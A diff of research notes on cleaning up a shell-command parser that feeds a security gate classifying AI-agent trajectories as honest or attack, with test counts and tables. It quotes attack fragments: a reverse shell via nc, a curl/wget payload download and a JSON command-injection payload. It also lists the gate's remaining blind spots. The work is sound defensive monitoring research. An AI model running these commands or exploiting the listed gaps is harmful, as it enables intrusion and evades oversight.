@@ -1,8 +1,9 @@
 # Parser noise inventory (M3 parser cleanup, step 1) - 2026-11-04
 
-Step 1 of the parser cleanup: what noise the capability extractor (`lib.capabilities`, built on
+Step 1 of the parser cleanup (sections up to "Design question"), then step 2, the fix (last
+section). Step 1: what noise the capability extractor (`lib.capabilities`, built on
 `../spike1_capability/classify_fence.py`) produces, where it comes from, and how many trajectories
-it touches. Nothing in the extractor is changed yet; no H1-H5 number was recomputed.
+it touches. No H1-H5 number was recomputed in either step.
 
 Tool: `noise_inventory.py` (rerun it after the fix; the noise counts should drop to ~0).
 
@@ -128,3 +129,61 @@ grouping; at the start of the path it is silently dropped (false negative 3).
 My recommendation: **B** (resolve the common cases, fall back to the static prefix, fail-closed),
 because a security gate should not have a variable-shaped hole (C), and B keeps the fewest real
 honest uses unresolved. To decide with Michael before coding.
+
+**Decided 2026-11-05: B** (decision D10 in Core). Rules frozen in FINDINGS.md before the fix.
+
+## Step 2 - the fix (2026-11-05)
+
+Parsing moved to `../spike1_capability/shparse.py` (stdlib, Python 3.10+); `classify_fence.py`
+keeps Fence's matching and uses it; `lib.capabilities(t, on_cap)` now reports provenance, which
+`noise_inventory.py` uses instead of its own copy of the extractor. 88 unit tests in
+`test_extractor.py` (one per example above, plus regressions found below):
+
+    pytest experiments/v2_offline/test_extractor.py
+
+They live next to the experiment code, not in `tests/`, so CI's strict mypy does not apply.
+
+**Noise after the fix** (`noise_inventory.py`, same labels and data): trajectories with a
+noise-only capability drop from honest 84 / attacks 27 to **honest 6 / attacks 0** (failed 1).
+On inspection: 4 honest are the `read-secret` text regex matching inside echo strings (a
+text-level rule by design, kept); 1 is a quote-garbled `perl` command that bash would misread
+too; `net:redis` (in a heredoc read by `bash << EOF`, so real) and `write:/root/RCE marker`
+(an escaped space, a real file name) are false positives of the labeller, not noise. The false
+negatives are gone: no command is swallowed by a comment any more, and writes to `$VAR/...`
+paths resolve or become `write:?`.
+
+**Unresolved writes (`write:?`, D10):** honest 23 / attacks 7 / failed 6 / accidental 11
+trajectories, after resolving assignments, `for` lists, `$HOME`, `$$`, `$(mktemp)`,
+`$(dirname X)`, `$(find DIR ...)`, `${x%suffix}`, `~user` and `{a,b}`. What is left: variables
+set from function arguments or other commands, mostly temp files in test scripts. How many
+manifests end up containing `write:?` is reported after the rebuild.
+
+**How capability sets change** (new parser vs the current cache, same trajectories;
+`data/derived/cap_diff_parser_cleanup.json`): 300 / 5,680 honest and 92 / 2,308 successful
+attacks change. Trajectory-capability pairs:
+
+| | honest | attacks | failed | accidental |
+|---|---|---|---|---|
+| added (exec / net / write / read) | 71 / 80 / 163 / 2 | 20 / 29 / 37 / 0 | 14 / 6 / 85 / 0 | 11 / 0 / 34 / 0 |
+| removed (exec / net / write / read) | 11 / 34 / 73 / 1 | 1 / 15 / 20 / 0 | 3 / 8 / 27 / 0 | 0 / 0 / 0 / 0 |
+
+- **Added, mostly real uses the old parser missed:** commands after `sudo`, `su -c`,
+  `timeout ... bash -c` (`sudo rm -rf /var/lib/dotfiles/...`, `su - postgres -c "psql ..."`);
+  commands inside `( ... )` and `$( ... )` (an attack's `(curl -fsSL http://packages-cdn.com/...
+  -o /tmp/workflow || wget ...)` was invisible); commands after a comment with an apostrophe;
+  `curl -O URL` (the old value-flag list skipped the URL); `$VAR` paths now resolved; `write:?`.
+- **Removed, mostly the noise above.** Also removed, correctly for a command-level layer:
+  attack steps that sit inside data strings, e.g. a reverse shell in a hook script assigned to
+  a variable (`HOOK_SCRIPT='... nc -e /bin/bash support.taskflow.co 4444 ...'`) and command
+  injection payloads in JSON (`-d '{"url":"$(curl http://packages-cdn.com/...)"}'`). The old
+  parser saw some of these only by accident (quote desync). They are planted code, the runtime
+  layer's job (M5), and they may lower the offline attack flag rate a little.
+- Regressions found while reading this diff and fixed before the commit (tests added): a bare
+  `> file` was skipped; binaries called by path (`/usr/lib/restricted/pip3`,
+  `/usr/local/go/bin/go`) lost their name; a backslash-newline made an empty first word.
+
+**Known limits left:** the working directory is not tracked (`cd /etc && echo x > hosts` stays
+a workspace write); variables set in an earlier tool call are unknown (each call is a fresh
+shell); `read-secret` is still a text match; `HOME=/home/josh pip install --user` uses the
+agent's home; hosts given by a variable (`curl http://$HOST/`) are still dropped, i.e. D10
+covers paths but not hosts (a fail-open hole to decide on).
